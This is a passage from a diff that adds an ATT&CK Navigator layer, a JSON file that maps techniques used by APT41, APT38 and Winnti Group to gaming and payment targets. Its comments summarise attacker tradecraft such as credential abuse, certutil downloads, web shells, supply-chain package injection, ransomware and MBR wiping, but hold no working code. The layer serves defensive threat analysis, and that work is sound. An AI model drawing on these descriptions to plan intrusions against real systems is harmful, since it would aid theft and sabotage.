+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1078",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used compromised credentials to log on to other systems.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1078",
+      "tactic": "privilege-escalation",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used compromised credentials to log on to other systems.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1078",
+      "tactic": "initial-access",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used compromised credentials to log on to other systems.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1078.003",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has validated stolen credentials against the local macOS authentication database using directory services prior to exfiltration.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.003",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has validated stolen credentials against the local macOS authentication database using directory services prior to exfiltration.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.003",
+      "tactic": "privilege-escalation",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has validated stolen credentials against the local macOS authentication database using directory services prior to exfiltration.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.003",
+      "tactic": "initial-access",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has validated stolen credentials against the local macOS authentication database using directory services prior to exfiltration.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.004",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used victim maintainer accounts for the npm Registry to publish malicious packages.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.004",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used victim maintainer accounts for the npm Registry to publish malicious packages.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.004",
+      "tactic": "privilege-escalation",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used victim maintainer accounts for the npm Registry to publish malicious packages.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1078.004",
+      "tactic": "initial-access",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used victim maintainer accounts for the npm Registry to publish malicious packages.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1082",
+      "tactic": "discovery",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 uses multiple built-in commands such as <code>systeminfo</code> and `net config Workstation` to enumerate victim system basic configuration information. | [G0082 APT38] APT38 has attempted to get detailed information about a compromised host, including the operating system, version, patches, hotfixes, and service packs. APT38 has executed malware to collect current user, host name, sys…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1083",
+      "tactic": "discovery",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 has executed <code>file /bin/pwd</code> on exploited victims, perhaps to return architecture related information. | [G0044 Winnti Group] Winnti Group has used a program named ff.exe to search for specific documents on compromised hosts.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0044 Winnti Group, G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1087.001",
+      "tactic": "discovery",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used built-in <code>net</code> commands to enumerate local administrator groups.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1087.002",
+      "tactic": "discovery",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used built-in <code>net</code> commands to enumerate domain administrator users.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1090",
+      "tactic": "command-and-control",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [C0017 C0017] During C0017, APT41 used the Cloudflare CDN to proxy C2 traffic. | [G0096 APT41] APT41 used a tool called CLASSFON to covertly proxy network communications.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1098.007",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 has added user accounts to the User and Admin groups.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1098.007",
+      "tactic": "privilege-escalation",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 has added user accounts to the User and Admin groups.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1102",
+      "tactic": "command-and-control",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [C0040 APT41 DUST] APT41 DUST used compromised Google Workspace accounts for command and control. | [C0017 C0017] During C0017, APT41 used the Cloudflare services for C2 communications.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017, C0040 APT41 DUST"
+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1102.001",
+      "tactic": "command-and-control",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [C0017 C0017] During C0017, APT41 used dead drop resolvers on two separate tech community forums for their KEYPLUG Windows-version backdoor; notably APT41 updated the community forum posts frequently with new dead drop resolvers duri… | [G0096 APT41] APT41 used legitimate websites for C2 through dead drop resolvers (DDR), including GitHub, Pastebin, and Microsoft TechNet.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1104",
+      "tactic": "command-and-control",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used the storescyncsvc.dll BEACON backdoor to download a secondary backdoor.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1105",
+      "tactic": "command-and-control",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [C0040 APT41 DUST] APT41 DUST involved execution of `certutil.exe` via web shell to download the DUSTPAN dropper. | [G0096 APT41] APT41 used certutil to download additional files. APT41 downloaded post-exploitation tools such as Cobalt Strike via command shell following initial access. APT41 has uploaded Procdump and NATBypass to a staging directo…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017, C0040 APT41 DUST, G0044 Winnti Group, G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1106",
+      "tactic": "execution",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used the Windows API to execute code within a victim's system.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1110",
+      "tactic": "credential-access",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 performed password brute-force attacks on the local admin account. | [G0082 APT38] APT38 has used brute force techniques to attempt account access when passwords are unknown or when password hashes are unavailable.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1112",
+      "tactic": "defense-impairment",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 used a malware variant called GOODLUCK to modify the registry in order to steal credentials. | [G0082 APT38] APT38 uses a tool called CLEANTOAD that has the capability to modify Registry keys.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1112",
+      "tactic": "persistence",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 used a malware variant called GOODLUCK to modify the registry in order to steal credentials. | [G0082 APT38] APT38 uses a tool called CLEANTOAD that has the capability to modify Registry keys.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1115",
+      "tactic": "collection",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 used a Trojan called KEYLIME to collect data from the clipboard.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1119",
+      "tactic": "collection",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [C0040 APT41 DUST] APT41 DUST used tools such as SQLULDR2 and PINEGROVE to gather local system and database information.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0040 APT41 DUST"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1124",
+      "tactic": "discovery",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has run malware to discover the system time on compromised hosts.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1132.001",
+      "tactic": "command-and-control",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has utilized Base64 encoded HTTP POST communications to C2.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1133",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 compromised an online billing/payment service using VPN access between a third-party service provider and the targeted payment service.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1133",
+      "tactic": "initial-access",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 compromised an online billing/payment service using VPN access between a third-party service provider and the targeted payment service.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1134",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [C0017 C0017] During C0017, APT41 used a ConfuserEx obfuscated BADPOTATO exploit to abuse named-pipe impersonation for local `NT AUTHORITY\\SYSTEM` privilege escalation.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1134",
+      "tactic": "privilege-escalation",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [C0017 C0017] During C0017, APT41 used a ConfuserEx obfuscated BADPOTATO exploit to abuse named-pipe impersonation for local `NT AUTHORITY\\SYSTEM` privilege escalation.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1135",
+      "tactic": "discovery",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 used the <code>net share</code> command as part of network reconnaissance. | [G0082 APT38] APT38 has enumerated network shares on a compromised host.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1136.001",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 has created user accounts.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1140",
+      "tactic": "stealth",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [C0017 C0017] During C0017, APT41 used the DUSTPAN loader to decrypt embedded payloads. | [G0082 APT38] APT38 has used the RC4 algorithm to decrypt configuration data. APT38 has decocoded Base64 encoded PowerShell scripts prior to execution.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017, G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1189",
+      "tactic": "initial-access",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has conducted watering holes schemes to gain initial access to victims.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1190",
+      "tactic": "initial-access",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [C0017 C0017] During C0017, APT41 exploited CVE-2021-44207 in the USAHerds application and CVE-2021-44228 in Log4j, as well as other .NET deserialization, SQL injection, and directory traversal vulnerabilities to gain initial access. | [G0096 APT41] APT41 exploited CVE-2020-10189 against Zoho ManageEngine Desktop Central through unsafe deserialization, and CVE-2019-19781 to compromise Citrix Application Delivery Controllers (ADC) and gateway devices. APT41 leverage…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1195.001",
+      "tactic": "initial-access",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has injected malicious dependencies into software packages such as Axios and Mastra npm packages.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1195.002",
+      "tactic": "initial-access",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 gained access to production environments where they could inject malicious code into legitimate, signed files and widely distribute them to end users.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1197",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used BITSAdmin to download and install payloads.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1197",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used BITSAdmin to download and install payloads.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1197",
+      "tactic": "execution",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used BITSAdmin to download and install payloads.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1203",
+      "tactic": "execution",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 leveraged the follow exploits in their operations: CVE-2012-0158, CVE-2015-1641, CVE-2017-0199, CVE-2017-11882, and CVE-2019-3396.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1204.001",
+      "tactic": "execution",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used links to execute a malicious Visual Basic script. APT38 has directed users to navigate to a website under adversary control through the sharing of links in messages.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1204.002",
+      "tactic": "execution",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has attempted to lure victims into enabling malicious macros within email attachments. Additionally, APT38 has used malicious Word documents and shortcut files. APT38 has lured victims into opening malicious .scpt…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1213.003",
+      "tactic": "collection",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 cloned victim user Git repositories during intrusions.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1213.005",
+      "tactic": "collection",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has gathered Telegram Desktop messaging data from the applications data directories stored on the victim device to include cryptographic key material, and session mapping files that can recreate a compromised user…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1213.006",
+      "tactic": "collection",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [C0040 APT41 DUST] APT41 DUST collected data from victim Oracle databases using SQLULDR2. | [G0082 APT38] APT38 has copied Apple Notes database from its application container and staged for upload.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0040 APT41 DUST, G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1217",
+      "tactic": "discovery",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has collected browser bookmark information to learn more about compromised hosts, obtain personal information about users, and acquire details about internal network resources. APT38 has also used malware capable…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1218.001",
+      "tactic": "stealth",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 used compiled HTML (.chm) files for targeting. | [G0082 APT38] APT38 has used CHM files to move concealed payloads.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1218.005",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used a renamed version of `mshta.exe` to execute malicious HTML files.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1218.007",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used `msiexec.exe` to execute malicious files.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1218.011",
+      "tactic": "stealth",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 has used rundll32.exe to execute a loader. | [G0082 APT38] APT38 has used rundll32.exe to execute binaries, scripts, and Control Panel Item files and to execute code via proxy to avoid triggering security tools.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1222.002",
+      "tactic": "defense-impairment",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has changed file and directory permissions using `chmod 777`.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1480",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has leveraged file discovery actions to determine if a predetermined file is present prior to execution to prevent redundant execution on a compromised device.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1480.001",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 has encrypted payloads using the Data Protection API (DPAPI), which relies on keys tied to specific user accounts on specific machines. APT41 has also environmentally keyed second stage malware with an RC5 key der…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1480.002",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has created a mutex to avoid duplicate execution.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1484.001",
+      "tactic": "defense-impairment",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used scheduled tasks created via Group Policy Objects (GPOs) to deploy ransomware.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1484.001",
+      "tactic": "privilege-escalation",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 used scheduled tasks created via Group Policy Objects (GPOs) to deploy ransomware.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1485",
+      "tactic": "impact",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used a custom secure delete function to make deleted files unrecoverable.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1486",
+      "tactic": "impact",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 used a ransomware called Encryptor RaaS to encrypt files on the targeted systems and provide a ransom note to the user. APT41 also used Microsoft Bitlocker to encrypt workstations and Jetico’s BestCrypt to encrypt… | [G0082 APT38] APT38 has used Hermes ransomware to encrypt files with AES256.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1496.001",
+      "tactic": "impact",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 deployed a Monero cryptocurrency mining tool in a victim’s environment.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1505.003",
+      "tactic": "persistence",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [C0017 C0017] During C0017, APT41 deployed JScript web shells through the creation of malicious ViewState objects. | [C0040 APT41 DUST] APT41 DUST involved use of web shells such as ANTSWORD and BLUEBEAM for persistence.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "C0017 C0017, C0040 APT41 DUST, G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1518",
+      "tactic": "discovery",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has enumerated installed applications to build an inventory of the system’s software environment.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1518.001",
+      "tactic": "discovery",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has identified security software, configurations, defensive tools, and sensors installed on a compromised system. APT38 has also executed malware implants to enumerate all installed applications on Windows hosts i…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1529",
+      "tactic": "impact",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has used a custom MBR wiper named BOOTWRECK, which will initiate a system reboot after wiping the victim's MBR.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1542.003",
+      "tactic": "stealth",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 deployed Master Boot Record bootkits on Windows systems to hide their malware and maintain persistence on victim systems.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1542.003",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#f4a261",
+      "comment": "[GAMING] [G0096 APT41] APT41 deployed Master Boot Record bootkits on Windows systems to hide their malware and maintain persistence on victim systems.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1543.001",
+      "tactic": "persistence",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has executed a multiplatform implant that placed launch agents in ~/Library/NodePackages/ to establish persistence on macOS.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1543.001",
+      "tactic": "privilege-escalation",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has executed a multiplatform implant that placed launch agents in ~/Library/NodePackages/ to establish persistence on macOS.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1543.003",
+      "tactic": "persistence",
+      "score": 2,
